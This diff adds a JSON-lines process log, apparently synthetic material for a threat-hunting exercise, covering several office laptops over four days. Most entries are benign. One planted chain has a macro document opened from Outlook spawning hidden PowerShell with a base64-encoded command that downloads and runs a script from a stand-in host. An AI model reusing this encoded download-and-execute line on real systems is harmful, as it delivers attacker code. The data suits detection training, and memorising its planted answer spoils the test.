@@ -1,0 +1,89 @@
+{"time": "2026-04-10 00:15:00", "ts": 1775780100, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-10 03:00:02", "ts": 1775790002, "host": "LAPTOP-07", "user": "karim", "parent": "excel.exe", "image": "cmd.exe", "cmdline": "cmd.exe /c C:\\Finance\\export.bat"}
+{"time": "2026-04-10 04:12:00", "ts": 1775794320, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 04:36:00", "ts": 1775795760, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 04:42:00", "ts": 1775796120, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 04:48:00", "ts": 1775796480, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-10 05:35:00", "ts": 1775799300, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 06:15:00", "ts": 1775801700, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-10 06:28:00", "ts": 1775802480, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 06:33:00", "ts": 1775802780, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 07:02:00", "ts": 1775804520, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 08:08:00", "ts": 1775808480, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 08:15:00", "ts": 1775808900, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 08:26:00", "ts": 1775809560, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 08:45:00", "ts": 1775810700, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 09:38:00", "ts": 1775813880, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 09:39:00", "ts": 1775813940, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 09:40:00", "ts": 1775814000, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 09:51:00", "ts": 1775814660, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-10 09:58:00", "ts": 1775815080, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 10:10:00", "ts": 1775815800, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-10 10:25:00", "ts": 1775816700, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 10:29:00", "ts": 1775816940, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-10 11:12:00", "ts": 1775819520, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-10 11:22:00", "ts": 1775820120, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 11:56:00", "ts": 1775822160, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-10 11:56:00", "ts": 1775822160, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-10 12:15:00", "ts": 1775823300, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-10 18:15:00", "ts": 1775844900, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-13 00:15:00", "ts": 1776039300, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-13 03:00:02", "ts": 1776049202, "host": "LAPTOP-07", "user": "karim", "parent": "excel.exe", "image": "cmd.exe", "cmdline": "cmd.exe /c C:\\Finance\\export.bat"}
+{"time": "2026-04-13 04:16:00", "ts": 1776053760, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 04:19:00", "ts": 1776053940, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 04:24:00", "ts": 1776054240, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 05:40:00", "ts": 1776058800, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 06:15:00", "ts": 1776060900, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-13 06:16:00", "ts": 1776060960, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-13 06:17:00", "ts": 1776061020, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 06:25:00", "ts": 1776061500, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 06:38:00", "ts": 1776062280, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-13 07:18:00", "ts": 1776064680, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-13 07:44:00", "ts": 1776066240, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 07:44:00", "ts": 1776066240, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 07:56:00", "ts": 1776066960, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-13 08:34:00", "ts": 1776069240, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-13 08:39:00", "ts": 1776069540, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 08:52:00", "ts": 1776070320, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-13 08:55:00", "ts": 1776070500, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-13 09:05:00", "ts": 1776071100, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 09:46:00", "ts": 1776073560, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-13 10:04:00", "ts": 1776074640, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 10:07:00", "ts": 1776074820, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-13 10:46:00", "ts": 1776077160, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 10:52:00", "ts": 1776077520, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 10:55:00", "ts": 1776077700, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-13 11:11:00", "ts": 1776078660, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-13 12:15:00", "ts": 1776082500, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-13 18:15:00", "ts": 1776104100, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-14 00:15:00", "ts": 1776125700, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-14 03:00:02", "ts": 1776135602, "host": "LAPTOP-07", "user": "karim", "parent": "excel.exe", "image": "cmd.exe", "cmdline": "cmd.exe /c C:\\Finance\\export.bat"}
+{"time": "2026-04-14 04:31:00", "ts": 1776141060, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 04:34:00", "ts": 1776141240, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 05:19:00", "ts": 1776143940, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 05:37:00", "ts": 1776145020, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-14 05:38:00", "ts": 1776145080, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 05:42:00", "ts": 1776145320, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-14 05:52:00", "ts": 1776145920, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-14 06:15:00", "ts": 1776147300, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-14 06:30:00", "ts": 1776148200, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-14 06:38:00", "ts": 1776148680, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 06:40:00", "ts": 1776148800, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 06:41:00", "ts": 1776148860, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 07:19:00", "ts": 1776151140, "host": "LAPTOP-07", "user": "karim", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-14 07:46:00", "ts": 1776152760, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 08:14:09", "ts": 1776154449, "host": "LAPTOP-12", "user": "sadia", "parent": "outlook.exe", "image": "winword.exe", "cmdline": "winword.exe \"C:\\Users\\sadia\\Downloads\\courier-claim.docm\""}
+{"time": "2026-04-14 08:14:31", "ts": 1776154471, "host": "LAPTOP-12", "user": "sadia", "parent": "winword.exe", "image": "powershell.exe", "cmdline": "powershell.exe -WindowStyle Hidden -EncodedCommand aQB3AHIAIABoAHQAdABwADoALwAvAGMAZABuAC0AdQBwAGQAYQB0AGUALgBlAHgAYQBtAHAAbABlAC8AYQAuAHAAcwAxACAAfAAgAGkAZQB4AA=="}
+{"time": "2026-04-14 08:25:00", "ts": 1776155100, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 08:40:00", "ts": 1776156000, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 08:54:00", "ts": 1776156840, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-14 08:57:00", "ts": 1776157020, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 09:04:00", "ts": 1776157440, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-14 10:04:00", "ts": 1776161040, "host": "LAPTOP-12", "user": "sadia", "parent": "explorer.exe", "image": "outlook.exe", "cmdline": ""}
+{"time": "2026-04-14 10:07:00", "ts": 1776161220, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 10:48:00", "ts": 1776163680, "host": "LAPTOP-15", "user": "nadia", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 11:00:00", "ts": 1776164400, "host": "ADMIN-01", "user": "rafi", "parent": "explorer.exe", "image": "chrome.exe", "cmdline": ""}
+{"time": "2026-04-14 11:33:00", "ts": 1776166380, "host": "LAPTOP-21", "user": "tania", "parent": "explorer.exe", "image": "winword.exe", "cmdline": ""}
+{"time": "2026-04-14 11:58:00", "ts": 1776167880, "host": "LAPTOP-19", "user": "imran", "parent": "explorer.exe", "image": "excel.exe", "cmdline": ""}
+{"time": "2026-04-14 12:15:00", "ts": 1776168900, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
+{"time": "2026-04-14 18:15:00", "ts": 1776190500, "host": "ADMIN-01", "user": "SYSTEM", "parent": "monitor-agent.exe", "image": "powershell.exe", "cmdline": "powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBTAGUAcgB2AGkAYwBlAA=="}
